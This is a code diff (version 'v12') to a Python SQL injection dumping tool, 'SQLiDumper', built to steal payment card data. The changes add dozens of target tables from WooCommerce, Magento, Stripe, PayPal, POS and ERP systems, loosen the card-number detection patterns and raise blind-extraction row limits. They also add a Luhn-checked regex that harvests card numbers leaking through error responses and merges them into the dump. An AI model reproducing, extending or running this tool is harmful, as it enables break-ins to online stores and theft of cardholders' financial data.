@@ -135,12 +135,20 @@ class SQLiDumper:
             "wp_woocommerce_payment_tokens", "wp_wc_order_stats",
             "wp_wc_customer_lookup", "wp_woocommerce_sessions",
             "wp_woo_customer_lookup",
+            # v12: Critical missing WooCommerce tables
+            "wp_postmeta", "wp_wc_order_product_lookup",
+            "wp_wc_order_addresses", "wp_woocommerce_order_itemmeta",
+            "wp_posts",  # order posts with payment meta
         ],
         # ---- Magento payment-specific tables ----
         "magento_payments": [
             "sales_order", "sales_order_payment", "sales_flat_order_payment",
             "vault_payment_token", "customer_entity",
             "sales_flat_order", "sales_credit_memo",
+            # v12: Magento 2 missing tables
+            "sales_order_grid", "customer_grid_flat",
+            "sales_payment_transaction", "vault_payment_token_order_payment_link",
+            "quote_payment", "sales_order_address",
         ],
         # ---- PrestaShop ----
         "prestashop": [
@@ -249,6 +257,46 @@ class SQLiDumper:
             "order_payments", "order_billing", "order_checkout",
             "cc_storage", "saved_payment", "payment_vault",
             "card_storage", "customer_payment",
+        ],
+        # ---- v12: PayPal IPN / webhook tables ----
+        "paypal_ipn": [
+            "paypal_ipn", "ipn_log", "paypal_payment_transaction",
+            "paypal_settlement_report_row", "paypal_cert",
+            "paypal_billing_agreement", "paypal_billing_agreement_order",
+        ],
+        # ---- v12: Stripe webhook / event tables ----
+        "stripe_events": [
+            "stripe_events", "webhook_events", "stripe_webhook_log",
+            "payment_intent_log", "stripe_customers", "stripe_charges",
+            "stripe_payment_intents", "stripe_sources",
+        ],
+        # ---- v12: POS / terminal / card-present tables ----
+        "pos_terminal": [
+            "pos_transactions", "terminal_transactions", "card_present_payments",
+            "emv_transactions", "terminal_log", "pos_orders", "pos_payments",
+            "register_transactions", "cash_register",
+        ],
+        # ---- v12: CRM / ERP / accounting tables ----
+        "crm_erp": [
+            "payment_records", "ar_payments", "ap_payments", "cash_receipts",
+            "accounts_receivable", "customer_ledger", "payment_journal",
+            "receipt", "receipts", "collection", "collections",
+        ],
+        # ---- v12: Laravel Cashier (Stripe) ----
+        "laravel_cashier": [
+            "subscriptions", "subscription_items", "customer_columns",
+            "cashier_payments", "user_subscriptions",
+        ],
+        # ---- v12: Django Oscar / Satchmo ----
+        "django_oscar": [
+            "order_order", "payment_source", "payment_transaction",
+            "payment_bankcard", "payment_sourcetype",
+            "basket_basket", "order_line",
+        ],
+        # ---- v12: Volusion / BigCommerce ----
+        "volusion_bc": [
+            "Orders_CreditCard", "order_transactions",
+            "store_credit", "order_coupons",
         ],
         # ---- v9.7: Subscription / recurring billing tables ----
         "subscriptions": [
@@ -429,7 +477,7 @@ class SQLiDumper:
     def __init__(self, scanner: SQLiScanner = None, output_dir: str = None,
                  max_rows: int = 500, timeout: int = 20,
                  blind_enabled: bool = True, blind_time_delay: float = 3.0,
-                 blind_max_rows: int = 50):
+                 blind_max_rows: int = 150):
         self.scanner = scanner or SQLiScanner(timeout=timeout)
         self.output_dir = output_dir or os.path.join(os.path.dirname(__file__), "dumps")
         self.max_rows = max_rows
@@ -608,14 +656,14 @@ class SQLiDumper:
                 key_entry[col] = val_str
             elif re.match(r'FLWSECK-[A-Za-z0-9]{20,}$', val_str):
                 key_entry[col] = val_str
-            elif re.match(r'^[3-6]\d{12,18}$', val_str.replace(" ", "").replace("-", "")):
+            elif re.match(r'^[1-9]\d{12,18}$', val_str.replace(" ", "").replace("-", "")):
                 card_entry[col] = val_str
-            elif re.match(r'^\d{4}[*Xx]{4,8}\d{4}$', val_str):
+            elif re.match(r'^\d{4}[*Xx.#\-]{2,16}\d{4}$', val_str):
                 card_entry[col] = val_str
         
         has_card_number = any(
-            re.match(r'^[3-6]\d{12,18}$', str(v).replace(' ', '').replace('-', ''))
-            or re.match(r'^\d{4}[*Xx]{4,8}\d{4}$', str(v))
+            re.match(r'^[1-9]\d{12,18}$', str(v).replace(' ', '').replace('-', ''))
+            or re.match(r'^\d{4}[*Xx.#\-]{2,16}\d{4}$', str(v))
             for v in card_entry.values()
         ) if card_entry else False
         if card_entry and has_card_number:
@@ -853,6 +901,10 @@ class SQLiDumper:
             if not body:
                 continue
             
+            # v12: Scan error response body for incidental card data leakage
+            # (e.g. MSSQL conversion errors, MySQL duplicate entry with card numbers)
+            self._scan_body_for_cards(body)
+            
             val = self._parse_error_value(body)
             if val:
                 return val
@@ -901,6 +953,47 @@ class SQLiDumper:
                 return val
         
         return None
+
+    # v12: Incidental card captures from error/response bodies
+    _incidental_cards: List[Dict] = []
+    _incidental_seen: set = set()
+
+    _BODY_CC_RE = re.compile(
+        r'(?<![0-9])'
+        r'(?:4\d{3}[\s\-]?\d{4}[\s\-]?\d{4}[\s\-]?\d{1,4}'   # Visa
+        r'|5[1-5]\d{2}[\s\-]?\d{4}[\s\-]?\d{4}[\s\-]?\d{4}'   # MC 51-55
+        r'|2(?:22[1-9]|2[3-9]\d|[3-6]\d{2}|7[01]\d|720)\d{12}' # MC 2-series
+        r'|3[47]\d{2}[\s\-]?\d{6}[\s\-]?\d{5}'                 # Amex
+        r'|6(?:011|5\d{2})\d{12}'                                # Discover
+        r'|62\d{14,17})'                                         # UnionPay
+        r'(?![0-9])'
+    )
+
+    def _scan_body_for_cards(self, body: str) -> None:
+        """Scan any response body for incidental card numbers (error messages, debug output)."""
+        if not body or len(body) < 13:
+            return
+        for m in self._BODY_CC_RE.finditer(body):
+            raw = m.group()
+            digits = re.sub(r'[\s\-]', '', raw)
+            if digits in self._incidental_seen or len(digits) < 13:
+                continue
+            # Quick Luhn check inline
+            total = 0
+            for i, d in enumerate(reversed(digits)):
+                n = int(d)
+                if i % 2 == 1:
+                    n *= 2
+                    if n > 9:
+                        n -= 9
+                total += n
+            if total % 10 == 0:
+                self._incidental_seen.add(digits)
+                self._incidental_cards.append({
+                    'number': raw,
+                    'source': 'error_body_scan',
+                })
+                logger.info(f"[CardScan] Incidental card found in response body: {digits[:6]}...{digits[-4:]}")
 
     async def enumerate_tables(self, sqli: SQLiResult, 
                                session: aiohttp.ClientSession) -> List[str]:
@@ -2358,9 +2451,12 @@ class SQLiDumper:
                     kw in table.lower()
                     for kw in ("card", "cc", "credit", "payment_card", "billing_card")
                 )
-                if is_card_table and HAS_ADVANCED and not early_card_check(rows, min_rows=3):
+                # v12: Only skip on Luhn fail for strict card-name tables, check 10 rows
+                _strict_card_kw = ("card", "cc", "credit_card", "creditcard", "card_number")
+                _is_strict_card = any(kw in table.lower() for kw in _strict_card_kw)
+                if is_card_table and not _is_strict_card and HAS_ADVANCED and not early_card_check(rows, min_rows=10):
                     logger.info(f"[Luhn] Table '{table}' has no Luhn-valid cards in first "
-                               f"{min(3, len(rows))} rows — skipping as false-positive")
+                               f"{min(10, len(rows))} rows — skipping as false-positive")
                     continue
 
                 dump.data[table] = rows
@@ -2375,7 +2471,7 @@ class SQLiDumper:
                             for v in card_entry.values():
                                 import re as _re
                                 s = _re.sub(r'[\s\-]', '', str(v))
-                                if _re.match(r'^[3-6]\d{12,18}$', s):
+                                if _re.match(r'^[1-9]\d{12,18}$', s):
                                     card_num = s
                                     break
                             if card_num:
@@ -2414,6 +2510,9 @@ class SQLiDumper:
                     dump.tables[table] = []
                 if column not in dump.tables[table]:
                     dump.tables[table].append(column)
+            
+            # v12: Scan DIOS raw output for incidental card data
+            self._scan_body_for_cards(dios_raw)
         
         # Step 6: Advanced extraction — privileges, databases, hashes, file reads
         _elapsed = _time.monotonic() - _dump_start
@@ -2495,6 +2594,13 @@ class SQLiDumper:
                             logger.debug(f"Config credential parsing error: {e}")
             except Exception as e:
                 logger.debug(f"Advanced extraction error: {e}")
+        
+        # v12: Merge incidental cards found in error/response bodies
+        if self._incidental_cards:
+            dump.card_data.extend(self._incidental_cards)
+            logger.info(f"[CardScan] Merged {len(self._incidental_cards)} incidental cards from response bodies")
+            self._incidental_cards = []
+            self._incidental_seen = set()
         
         logger.info(f"Targeted dump complete for {sqli.url}: "
                     f"{len(dump.card_data)} card entries, "
